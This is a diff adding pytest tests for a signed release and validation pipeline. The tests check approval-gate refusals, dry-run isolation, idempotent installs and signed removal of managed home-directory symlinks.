+            "site_repo": cap.SITE_REPO,
+            "gate_tools_tendcf_rev": self.rev,
+            "expected_gate_tools_tree": self.tree,
+            "base_trust_root_path": self.trust_root_p,
+            "trusted_tuf_root_path": self.tuf_root_p,
+            "site_lock_path": ws.site_lock_path,
+            "manifest_path": manifest,
+            "artifacts_dir": ja_dir,
+            "previous_release_version": self.prev_version,
+            "plugins_toml_path": ws.plugins_path,
+            "pin_repos": {"tendcf": self.d / "tendcf-git"},
+            "host_ceilings": {ws.host.host_key: 11},
+            "require_host_ceilings": True,
+            "expected_job_a_run_id": ja_run,
+            "now": NOW,
+        }
+        if self.prev_version == 0:
+            common["first_release_bootstrap_path"] = bootstrap
+            common["expected_bootstrap_run_id"] = bp_run
+        else:
+            common["previous_release_dir"] = self.prev_dir
+            common["previous_hwm"] = self.prev_hwm
+            common["previous_site_lock_path"] = ws.site_lock_path
+            common["previous_plugins_toml_path"] = ws.plugins_path
+
+        def run_bp(out: Path, marker: Path | None) -> Any:
+            return _RP.run_job_b_prime(
+                head_commit=head,
+                head_tree=head_tree,
+                base_commit=self.prev_merge,
+                job_b_prime_run_id=bp_run,
+                output_dir=out,
+                attestation_signer=self.att_s,
+                ceremony_marker_path=marker,
+                **common,
+            )
+
+        marker: Path | None = None
+        try:
+            evaluation, _ = run_bp(self.d / f"jbp-{n}-plain", None)
+        except _RP.ReleasePipelineError as exc:
+            if "privileged_hunks_or_policy_tree_changed" not in str(exc):
+                raise
+            life.unmarked_refusals[n] = str(exc)
+            probe = self._write_marker(self.d / f"cm-{n}-probe.json", n=n, head=head, preview_sha="sha256:" + "00" * 32)
+            with pytest.raises(_RP.ReleasePipelineError) as probe_err:
+                run_bp(self.d / f"jbp-{n}-probe", probe)
+            found = re.search(r"expected sha256:([0-9a-f]{64})", str(probe_err.value))
+            assert found is not None, str(probe_err.value)
+            marker = self._write_marker(self.d / f"cm-{n}.json", n=n, head=head, preview_sha="sha256:" + found.group(1))
+            evaluation, _ = run_bp(self.d / f"jbp-{n}-marked", marker)
+            bp_out = self.d / f"jbp-{n}-marked"
+        else:
+            bp_out = self.d / f"jbp-{n}-plain"
+
+        review = self.d / f"human-review-{n}.json"
+        review.write_bytes(
+            _sign_jcs_doc(
+                {
+                    "schema_version": 1,
+                    "attestation_kind": "human-preview-approval",
+                    "site_repo": cap.SITE_REPO,
+                    "head_commit": head,
+                    "head_tree": head_tree,
+                    "job_a_run_id": ja_run,
+                    "job_b_prime_run_id": bp_run,
+                    "preview_sha256": evaluation.preview_sha256,
+                    "approved_at": _TUF.format_utc_timestamp(NOW - datetime.timedelta(minutes=1)),
+                    "expires_at": _TUF.format_utc_timestamp(NOW + datetime.timedelta(hours=12)),
+                },
+                self.cer_s,
+            )
+        )
+        rel_dir = self.d / f"release-{n}"
+        b_common = {k: v for k, v in common.items() if k != "now"}
+        verified = _RP.run_job_b(
+            approved_head_commit=head,
+            merge_commit=merge,
+            merged_tree=head_tree,
+            output_release_dir=rel_dir,
+            targets_signers=(self.tgt_s,),
+            snapshot_signers=(self.snap_s,),
+            timestamp_signers=(self.ts_s,),
+            expected_base_commit=self.prev_merge,
+            expected_job_b_prime_run_id=bp_run,
+            approval_path=bp_out / "job-b-prime-approval.json",
+            human_review_path=review,
+            ceremony_marker_path=marker,
+            now=NOW,
+            **b_common,
+        )
+        assert verified.targets.version == n
+        life.release_dirs[n] = rel_dir
+        self.prev_version = n
+        self.prev_dir = rel_dir
+        self.prev_hwm = verified.next_high_water_mark
+        self.prev_merge = merge
+
+
+@pytest.fixture(scope="module")
+def lifecycle(tmp_path_factory: pytest.TempPathFactory) -> SignedLifecycle:
+    d = tmp_path_factory.mktemp("u03-lifecycle").resolve()
+    ws = _make_workspace(d)
+    life = SignedLifecycle(workdir=d, ws=ws)
+    with pytest.MonkeyPatch.context() as mp:
+        mp.delenv("TENDCF_DIR", raising=False)
+        pipe = _Pipeline(d, ws)
+        for n in cap.RELEASES:
+            pipe.release(n, life)
+    life.root_json = d / "root.json"
+    life.root_json.write_bytes(pipe.tuf_root_bytes)
+    life.confirmed_domains = tuple(
+        sorted(
+            name
+            for name, body in life.goals[1]["domains"].items()
+            if isinstance(body, dict) and body.get("coverage") == "comprehensive"
+        )
+    )
+    return life
+
+
+def test_d0_signed_releases_are_versioned_tree_bound_and_gate5_demands_opt_in(lifecycle: SignedLifecycle) -> None:
+    life = lifecycle
+    host = life.ws.host
+    assert sorted(life.release_dirs) == [1, 2, 3]
+    for n in cap.RELEASES:
+        assert life.goals[n]["schema_version"] == 11
+        assert life.goals[n]["host"] == host.host_key
+        assert (life.release_dirs[n] / f"{n}.targets.json").is_file()
+
+    tree_id = cap.TREE_NAME
+    _assert_single_writer_goal(life.goals[2], host, tree_id=tree_id, bundle=cap.BUNDLE)
+    tree_hex = _ade_entries(life.goals[2])["artifact-tree"][tree_id]["sha256"].split(":", 1)[1]
+    blob_hex = _ade_entries(life.goals[2])["file"][host.abs_path(cap.HELPER_REL)]["content"]["blob"]["sha256"].split(":", 1)[1]
+    assert (life.release_dirs[2] / "targets" / "trees" / f"sha256-{tree_hex}.tar").is_file()
+    assert (life.release_dirs[2] / "targets" / "blobs" / f"sha256-{blob_hex}").read_bytes() == cap.HELPER_BYTES
+    # Release 3 stages no trees/blobs at all (pure signed tombstones).
+    assert not (life.release_dirs[3] / "targets" / "trees").exists()
+    assert not (life.release_dirs[3] / "targets" / "blobs").exists()
+
+    # Privileged `.claude/*` symlink hunks are refused by Gate 5 until an explicit ceremony marker admits them.
+    assert 2 in life.unmarked_refusals
+    assert "privileged_hunks_or_policy_tree_changed" in life.unmarked_refusals[2]
+    assert 3 in life.unmarked_refusals
+
+
+class _Device:
+    """Drives the real pure-stdlib `tools/tendcf_validate.py` CLI under `python3 -I -S -W error`."""
+
+    def __init__(self, life: SignedLifecycle, state: Path, anchor: Path | None, sentinel_home: Path) -> None:
+        self.life = life
+        self.state = state
+        self.anchor = anchor
+        self.env = {
+            "PATH": os.environ.get("PATH", "/usr/bin:/bin"),
+            "HOME": os.fspath(sentinel_home),
+            "TENDCF_ALLOW_TEST_CLOCK": "1",
+            "TENDCF_ALLOW_SIMULATED_ANCHOR": "1",
+        }
+
+    def run(self, *args: str, ok: bool = True) -> tuple[int, dict[str, Any]]:
+        proc = subprocess.run(
+            [sys.executable, "-I", "-S", "-W", "error", os.fspath(TOOLS_DIR / "tendcf_validate.py"), *args],
+            capture_output=True,
+            text=True,
+            env=self.env,
+            timeout=120,
+            check=False,
+        )
+        if ok:
+            assert proc.returncode == 0, f"args={args}\nstdout={proc.stdout}\nstderr={proc.stderr}"
+            assert proc.stderr == "", f"unexpected stderr for {args}: {proc.stderr!r}"
+            return proc.returncode, json.loads(proc.stdout)
+        assert proc.returncode != 0, f"expected failure for {args}\nstdout={proc.stdout}"
+        return proc.returncode, json.loads(proc.stderr or proc.stdout)
+
+    def init(self, *, consent: bool) -> dict[str, Any]:
+        assert self.life.root_json is not None
+        args = [
+            "init",
+            "--state-dir", os.fspath(self.state),
+            "--bootstrap-root", os.fspath(self.life.root_json),
+            "--host-id", self.life.ws.host.host_id,
+            "--host-key", self.life.ws.host.host_key,
+            "--max-schema-version", "11",
+            "--expected-supervisor", "launchd",
+            "--now", NOW_S,
+        ]
+        if consent:
+            assert self.anchor is not None
+            args += ["--bootstrap-owner-key", OWNER_KEY, "--rollback-anchor", os.fspath(self.anchor)]
+        return self.run(*args)[1]
+
+    def confirm_args(self) -> list[str]:
+        out: list[str] = []
+        for dom in self.life.confirmed_domains:
+            out += ["--confirmed-domain", dom]
+        return out
+
+    def adopt(self, n: int, *, first: bool) -> dict[str, Any]:
+        """propose -> owner-signed record -> accept -> apply-user for release `n`; returns the apply-user report."""
+        rel = os.fspath(self.life.release_dirs[n])
+        confirm = self.confirm_args() if first else []
+        _, prop = self.run("propose", "--state-dir", os.fspath(self.state), "--release-dir", rel, *confirm, "--now", NOW_S)
+        assert prop["status"] == "proposed"
+        record: dict[str, Any] = {
+            "schema_version": 11,
+            "record_kind": "per-change",
+            "host": self.life.ws.host.host_key,
+            "signer": OWNER_KEY,
+            "sig_alg": "ed25519",
+            "nonce": prop["nonce"],
+            "approval_seq": n,
+            "proposed_sha256": prop["proposed_sha256"],
+            "briefing_sha256": prop["briefing_sha256"],
+            "verdict": "accept",
+            "ceremony_class": prop["ceremony_class"],
+        }
+        if prop.get("baseline_sha256"):
+            record["baseline_sha256"] = prop["baseline_sha256"]
+        body = _AE.jcs_dumps(record)
+        record["signature"] = "ed25519-sig:" + _SIGNER.sign(SEED_OWNER, body).hex()
+        rec_path = self.life.workdir / f"{self.state.name}-record-{n}.json"
+        rec_path.write_bytes(_AE.jcs_dumps(record))
+        _, acc = self.run(
+            "accept", "--state-dir", os.fspath(self.state), "--release-dir", rel,
+            "--record", os.fspath(rec_path), *confirm, "--now", NOW_S,
+        )
+        assert acc["status"] == "applied"
+        _, applied = self.run("apply-user", "--state-dir", os.fspath(self.state), "--now", NOW_S)
+        assert applied["status"] == "applied"
+        return applied
+
+    def doctor(self) -> dict[str, Any]:
+        return self.run("doctor", "--state-dir", os.fspath(self.state))[1]
+
+
+def _fresh_dirs(life: SignedLifecycle, tag: str) -> tuple[Path, Path, Path, Path]:
+    """Scratch `(state_dir, anchor_file, sentinel_home, legacy_checkout)` for one lifecycle run."""
+    base = life.workdir / f"run-{tag}"
+    state = base / "state"
+    state.mkdir(parents=True, mode=0o700)
+    anchor_dir = base / "anchor"
+    anchor_dir.mkdir(mode=0o700)
+    sentinel = base / "sentinel-home"
+    sentinel.mkdir()
+    return state, anchor_dir / "anchor.json", sentinel, base / "src" / "djbclark-ade"
+
+
+def _reset_home(life: SignedLifecycle, legacy_checkout: Path) -> dict[str, Path]:
+    home = Path(life.ws.host.home)
+    if home.exists():
+        shutil.rmtree(home)
+    home.mkdir()
+    return cap.prepare_legacy_home(home, legacy_checkout=legacy_checkout)
+
+
+def test_d1_isolated_verify_and_apply_dry_run_write_nothing_outside_scratch_state(lifecycle: SignedLifecycle) -> None:
+    life = lifecycle
+    state, _anchor, sentinel, checkout = _fresh_dirs(life, "preview")
+    legacy = _reset_home(life, checkout)
+    home = Path(life.ws.host.home)
+
+    # A "live" state dir that is never passed to any command; it must stay untouched too.
+    live_state = life.workdir / "run-preview" / "live-state-never-passed"
+    live_state.mkdir(mode=0o700)
+    (live_state / "sentinel").write_text("live\n", encoding="utf-8")
+
+    dev = _Device(life, state, None, sentinel)
+    dev.init(consent=False)
+
+    for n in cap.RELEASES:
+        rel = life.release_dirs[n]
+        before = {
+            "home": _tree_snapshot(home),
+            "live": _tree_snapshot(live_state),
+            "sentinel": _tree_snapshot(sentinel),
+            "release": _tree_snapshot(rel),
+            "checkout": _tree_snapshot(checkout),
+        }
+        _, verified = dev.run("verify", "--state-dir", os.fspath(state), "--release-dir", os.fspath(rel), "--now", NOW_S)
+        assert verified["status"] == "dry_run", verified
+        _, dry = dev.run(
+            "apply", "--dry-run", "--state-dir", os.fspath(state), "--release-dir", os.fspath(rel), "--now", NOW_S
+        )
+        assert dry["status"] == "dry_run", dry
+        goal_sha = hashlib.sha256((rel / "targets" / f"{life.ws.host.host_id}.goal.json").read_bytes()).hexdigest()
+        for report in (verified, dry):
+            assert report["new_version"] == n
+            assert report["host_id"] == life.ws.host.host_id
+            assert report["goal_sha256"] == goal_sha
+        after = {
+            "home": _tree_snapshot(home),
+            "live": _tree_snapshot(live_state),
+            "sentinel": _tree_snapshot(sentinel),
+            "release": _tree_snapshot(rel),
+            "checkout": _tree_snapshot(checkout),
+        }
+        assert after == before, f"release {n}: verify/apply --dry-run wrote outside the scratch state dir"
+
+    # Non-actuating: nothing was committed or staged as an active generation in the scratch state.
+    for name in ("hwm.json", "current", "blobs", "generations", "managed-links.tsv"):
+        assert not os.path.lexists(state / name), name
+    assert all(os.path.lexists(p) for p in legacy.values())
+
+
+def test_d2_vm_style_lifecycle_handoff_install_idempotence_and_signed_removal(lifecycle: SignedLifecycle) -> None:
+    life = lifecycle
+    host = life.ws.host
+    state, anchor, sentinel, checkout = _fresh_dirs(life, "lifecycle")
+    legacy = _reset_home(life, checkout)
+    home = Path(host.home)
+    dev = _Device(life, state, anchor, sentinel)
+    dev.init(consent=True)
+
+    unmanaged_before = legacy["unmanaged"].read_bytes()
+    paseo_target = os.readlink(legacy["paseo"])
+    checkout_before = _tree_snapshot(checkout)
+    assert unmanaged_before == cap.UNMANAGED_BYTES
+
+    # ---- Release 1: imperative-installer G-6 handoff (tombstones release the legacy checkout links).
+    dev.adopt(1, first=True)
+    assert not os.path.lexists(legacy["legacy_skill"])
+    assert not os.path.lexists(legacy["legacy_hook"])
+    assert _tree_snapshot(checkout) == checkout_before, "tombstones must remove links, never the checkout"
+    assert legacy["unmanaged"].read_bytes() == unmanaged_before
+    assert os.readlink(legacy["paseo"]) == paseo_target
+    assert not os.path.lexists(home / cap.HELPER_REL)
+    assert dev.doctor()["status"] == "ok"
+
+    # ---- Release 2: install the single-writer capsule.
+    dev.adopt(2, first=False)
+    entries = _ade_entries(life.goals[2])
+    tree_hex = entries["artifact-tree"][cap.TREE_NAME]["sha256"].split(":", 1)[1]
+    blob_hex = entries["file"][host.abs_path(cap.HELPER_REL)]["content"]["blob"]["sha256"].split(":", 1)[1]
+    helper = home / cap.HELPER_REL
+    assert helper.is_file() and not helper.is_symlink()
+    assert helper.stat().st_mode & 0o7777 == 0o755
+    assert hashlib.sha256(helper.read_bytes()).hexdigest() == blob_hex
+    assert helper.read_bytes() == cap.HELPER_BYTES
+
+    generation = state / "generations" / f"sha256-{tree_hex}"
+    for rel, relpath, member_bytes in (
+        (cap.SKILL_LINK_REL, cap.SKILL_RELPATH, None),
+        (cap.HOOK_LINK_REL, cap.HOOK_RELPATH, cap.HOOK_TREE_BYTES),
+    ):
+        link = home / rel
+        assert link.is_symlink()
+        assert os.readlink(link) == os.fspath(generation / relpath)
+        resolved = Path(os.path.realpath(link))
+        assert resolved.is_relative_to((state / "generations").resolve()), resolved
+        # The resolved target never lives inside (or under any ancestor of) a Git checkout.
+        for ancestor in (resolved, *resolved.parents):
+            assert not (ancestor / ".git").exists(), f"{resolved} resolves inside a Git checkout ({ancestor})"
+        if member_bytes is not None:
+            assert resolved.read_bytes() == member_bytes
+    assert (Path(os.path.realpath(home / cap.SKILL_LINK_REL)) / "SKILL.md").read_bytes() == cap.SKILL_BYTES
+
+    ledger = (state / "managed-links.tsv").read_text(encoding="utf-8")
+    assert str(home / cap.SKILL_LINK_REL) in ledger
+    assert str(home / cap.HOOK_LINK_REL) in ledger
+    assert cap.PASEO_SAMPLE_REL not in ledger
+    healthy = dev.doctor()
+    assert healthy["status"] == "ok"
+    assert healthy["finding_count"] == 0
+    assert legacy["unmanaged"].read_bytes() == unmanaged_before
+    assert os.readlink(legacy["paseo"]) == paseo_target
+
+    # Idempotent double convergence: a second `apply-user` leaves home, ledger and state byte-identical.
+    before_home = _tree_snapshot(home)
+    before_state = _tree_snapshot(state)
+    ledger_bytes = (state / "managed-links.tsv").read_bytes()
+    _, again = dev.run("apply-user", "--state-dir", os.fspath(state), "--now", NOW_S)
+    assert again["status"] == "applied"
+    assert _tree_snapshot(home) == before_home
+    assert (state / "managed-links.tsv").read_bytes() == ledger_bytes
+    assert {k: v for k, v in _tree_snapshot(state).items() if k != "lock"} == {
+        k: v for k, v in before_state.items() if k != "lock"
+    }
+
+    # ---- Release 3: signed removal (explicit tombstones), co-writer and unmanaged data preserved.
+    dev.adopt(3, first=False)
+    for rel in (cap.HELPER_REL, cap.SKILL_LINK_REL, cap.HOOK_LINK_REL):
+        assert not os.path.lexists(home / rel), rel
+    assert legacy["unmanaged"].read_bytes() == unmanaged_before
+    assert os.readlink(legacy["paseo"]) == paseo_target
+    assert _tree_snapshot(checkout) == checkout_before
+    assert dev.doctor()["status"] == "ok"
